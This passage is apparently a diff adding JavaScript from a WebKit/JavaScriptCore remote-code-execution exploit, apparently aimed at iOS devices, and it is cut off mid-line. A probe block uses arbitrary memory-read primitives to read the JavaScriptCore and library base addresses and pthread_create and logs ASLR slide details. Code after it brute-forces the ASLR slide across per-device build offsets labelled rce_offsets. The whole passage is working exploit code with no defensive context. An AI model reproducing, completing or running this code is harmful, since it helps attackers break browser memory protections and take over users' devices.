@@ -1,0 +1,40 @@
+  /* ===== v14 jit probe ===== */
+  try {
+    var _lg = (typeof log === "function") ? log : function (m) { try { console.log(m); } catch (e) {} };
+    var _rd = (typeof aar === "function") ? aar : ((typeof read64 === "function") ? read64 : ((typeof arb_read === "function") ? arb_read : null));
+    var _add = function (a, n) { return (typeof a === "bigint") ? a + BigInt(n) : a + n; };
+    _lg("V14 reader=" + (typeof _rd));
+    _lg("V14 jsc_base=0x" + jsc_base.toString(16) + " base=0x" + base.toString(16) + " slide=0x" + slide.toString(16) + " slide_align=0x" + (slide & 0x3fff).toString(16));
+    _lg("V14 dist_jsc_minus_base=0x" + (Number(jsc_base) - Number(base)).toString(16));
+    try { _lg("V14 a1 jsc_aligned=" + ((Number(jsc_base) % 0x4000) === 0)); } catch (e) { _lg("V14 a1 ERR " + e); }
+    try { _lg("V14 a2 base_aligned=" + ((Number(base) % 0x4000) === 0)); } catch (e) { _lg("V14 a2 ERR " + e); }
+    if (_rd) {
+      try { _lg("V14 a3 magic_jsc=0x" + _rd(jsc_base).toString(16)); } catch (e) { _lg("V14 a3 ERR " + e); }
+      try { _lg("V14 a4 magic_base=0x" + _rd(base).toString(16)); } catch (e) { _lg("V14 a4 ERR " + e); }
+      try { _lg("V14 a5 jsc_p8=0x" + _rd(_add(jsc_base, 8)).toString(16)); } catch (e) { _lg("V14 a5 ERR " + e); }
+      try { _lg("V14 a6 pc_first=0x" + _rd(pthread_create).toString(16)); } catch (e) { _lg("V14 a6 ERR " + e); }
+    }
+    _lg("V14 probe done");
+  } catch (e) { try { console.log("V14 outer ERR " + e); } catch (_) {} }
+  /* ===== end v14 probe ===== */
+            print('  ' + cand + ' slide_align 0x0 accept');
+            return cand;
+          }
+
+          device_model = null;
+          let _best = null;
+
+          print('jsc_off: ' + (globalFuncParseFloat - jsc_base).hex());
+          let _brute_slide = null;
+          if (p_deviceModel) {
+            const _ks = Object.keys(rce_offsets).filter(k2 => k2.indexOf(p_deviceModel + '_') === 0);
+            print('brute over ' + _ks.length + ' builds');
+            outer: for (const k2 of _ks) {
+              const o2 = rce_offsets[k2];
+              const b2 = o2.WebCore__ZZN7WebCoreL29allScriptExecutionContextsMapEvE8contexts;
+              for (let sl2 = 0x2000000n; sl2 > -0x2000000n; sl2 -= 0x4000n) {
+                const pp2 = read64(b2 + sl2);
+                if (pp2 < 0x100000000n || pp2 > 0x10000000000n) continue;
+                const ln2 = Number(read32(pp2 - 4n));
+                if (ln2 <= 0 || ln2 > 64) continue;
+                print('HIT ' + k2 + ' 
